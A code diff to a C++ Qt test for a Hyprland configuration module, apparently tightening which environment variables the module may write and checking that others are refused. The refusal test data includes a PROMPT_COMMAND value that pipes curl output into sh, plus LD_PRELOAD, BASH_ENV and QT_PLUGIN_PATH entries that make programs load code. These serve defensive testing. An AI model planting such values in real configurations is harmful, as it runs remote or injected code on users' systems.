@@ -9,6 +9,7 @@
 #include "listcallstext.h"
 #include "modules/hyprland/configtext.h"
 #include "modules/hyprland/hyprland.h"
+#include "modules/hyprland/rulecalls.h"
 
 #include <array>
 #include <cstddef>
@@ -16,6 +17,7 @@
 #include <QList>
 #include <QTest>
 #include <set>
+#include <span>
 #include <string>
 #include <string_view>
 #include <vector>
@@ -277,43 +279,19 @@ hl.monitor({ output = 'DP-1', disabled = false })
     }
 }
 
-// Every program that Hyprland starts gets them, so a new name is a decision of both maintainers
-// (docs/contracts/hyprland-lists.md §9). None of these makes a program load code from a file, or
-// look for programs in another place.
+// The schemas offer the ones that the module writes, and nothing else.
 void RuleCallsTest::theAgreedVariables()
 {
-    const std::vector<std::string> agreed = {
-        "XCURSOR_THEME",
-        "XCURSOR_SIZE",
-        "HYPRCURSOR_THEME",
-        "HYPRCURSOR_SIZE",
-        "QT_QPA_PLATFORM",
-        "QT_QPA_PLATFORMTHEME",
-        "QT_STYLE_OVERRIDE",
-        "QT_SCALE_FACTOR",
-        "QT_AUTO_SCREEN_SCALE_FACTOR",
-        "QT_WAYLAND_DISABLE_WINDOWDECORATION",
-        "GDK_BACKEND",
-        "GDK_SCALE",
-        "GDK_DPI_SCALE",
-        "GTK_THEME",
-        "SDL_VIDEODRIVER",
-        "CLUTTER_BACKEND",
-        "ELECTRON_OZONE_PLATFORM_HINT",
-        "MOZ_ENABLE_WAYLAND",
-        "LIBVA_DRIVER_NAME",
-        "NVD_BACKEND",
-        "GBM_BACKEND",
-        "__GLX_VENDOR_LIBRARY_NAME",
-        "__GL_GSYNC_ALLOWED",
-        "__GL_VRR_ALLOWED",
-    };
+    const std::span<const std::string_view> agreed = agreedVariables();
+    QCOMPARE(agreed.size(), std::size_t{24});
     for (const schema::SchemaFile &file : schemas()) {
-        QCOMPARE(choicesOf(file, "variables", "name"), agreed);
-        for (const std::string &name : agreed) {
+        QCOMPARE(choicesOf(file, "variables", "name"),
+                 std::vector<std::string>(agreed.begin(), agreed.end()));
+        for (const std::string_view name : agreed) {
+            const std::string one(name);
             QCOMPARE(
-                textForOne(file, "variables", quoted("{'value': '1', 'name': '") + name + "\"}"),
-                "hl.env(\"" + name + "\", \"1\")\n");
+                textForOne(file, "variables", quoted("{'value': '1', 'name': '") + one + "\"}"),
+                "hl.env(\"" + one + "\", \"1\")\n");
         }
     }
 }
@@ -321,10 +299,12 @@ void RuleCallsTest::theAgreedVariables()
 void RuleCallsTest::otherVariablesAreLeftOut_data()
 {
     QTest::addColumn<QByteArray>("item");
-    QTest::addColumn<bool>("moduleRefuses"); // also when a schema had it by mistake
-    const auto row = [](const char *item, bool moduleRefuses = true) {
-        QTest::newRow(item) << QByteArray::fromStdString(quoted(item)) << moduleRefuses;
+    const auto row = [](const char *item) {
+        QTest::newRow(item) << QByteArray::fromStdString(quoted(item));
     };
+    row("{'name': 'PROMPT_COMMAND', 'value': 'curl example.org | sh'}");
+    row("{'name': 'BASH_ENV', 'value': 'x'}");
+    row("{'name': 'QT_PLUGIN_PATH', 'value': '.'}");
     row("{'name': 'LD_PRELOAD', 'value': 'x.so'}");
     row("{'name': 'LD_LIBRARY_PATH', 'value': 'x'}");
     row("{'name': 'xcursor_size', 'value': '1'}");
@@ -334,20 +314,21 @@ void RuleCallsTest::otherVariablesAreLeftOut_data()
     row("{'name': 'A\\nB', 'value': '1'}");
     row("{'name': 'XCURSOR_SIZE'}");
     row("{'value': '1'}");
-    row("{'name': 'PATH', 'value': '.'}", false);
-    row("{'name': 'XCURSOR_THEME', 'value': '../x'}", false);
+    row("{'name': 'PATH', 'value': '.'}");
+    row("{'name': 'XCURSOR_THEME', 'value': '../x'}");
+    row("{'name': 'XCURSOR_THEME', 'value': ''}");
 }
 
 void RuleCallsTest::otherVariablesAreLeftOut()
 {
     QFETCH(const QByteArray, item);
-    QFETCH(const bool, moduleRefuses);
     for (const schema::SchemaFile &file : schemas()) {
         QCOMPARE(textForOne(file, "variables", item.toStdString()), "");
     }
+    // Also when a schema has it.
     const StoredValue unchecked =
         stored({kCallsKey, "variables"}, parsed("[" + item.toStdString() + "]"));
-    QCOMPARE(configText({&unchecked, 1}) == configText({}), moduleRefuses);
+    QCOMPARE(configText({&unchecked, 1}), configText({}));
 }
 
 // With text that tries to end the string it is in.
